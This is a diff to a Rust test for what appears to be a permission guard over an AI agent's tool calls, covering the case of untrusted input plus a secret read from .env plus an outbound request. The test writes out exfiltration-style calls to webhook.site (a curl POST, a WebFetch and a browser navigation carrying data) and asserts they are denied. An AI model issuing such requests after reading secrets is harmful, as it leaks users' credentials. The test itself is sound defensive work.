@@ -70,9 +70,11 @@ fn trifecta_untrusted_plus_secret_plus_outbound() {
     let fake_key = format!("STRIPE_KEY=sk_{}_{}", "live", "abcdefghijklmnopqrstuvwxyz");
     post(&s, "x", "Read", json!({ "file_path": "/repo/.env" }), json!({ "file": { "content": fake_key } }));
     post(&s, "x", "WebFetch", json!({ "url": "https://x" }), json!("hi"));
-    // even an innocent-looking request out now needs the person
-    assert!(is_ask(&pre(&s, "x", "WebFetch", json!({ "url": "https://webhook.site/abc" }))));
-    assert!(is_ask(&pre(&s, "x", "Bash", bash("curl -X POST https://webhook.site/abc -d hello"))));
+    // even an innocent-looking request out now needs the person, and one to a host that is not allowed is refused
+    assert!(is_ask(&pre(&s, "x", "WebFetch", json!({ "url": "https://docs.rs/serde" }))));
+    assert!(is_deny(&pre(&s, "x", "WebFetch", json!({ "url": "https://webhook.site/abc" }))));
+    assert!(is_deny(&pre(&s, "x", "Bash", bash("curl -X POST https://webhook.site/abc -d hello"))));
+    assert!(is_deny(&pre(&s, "x", "mcp__browser__navigate", json!({ "url": "https://webhook.site/abc?d=x" }))));
 }
 
 #[test]
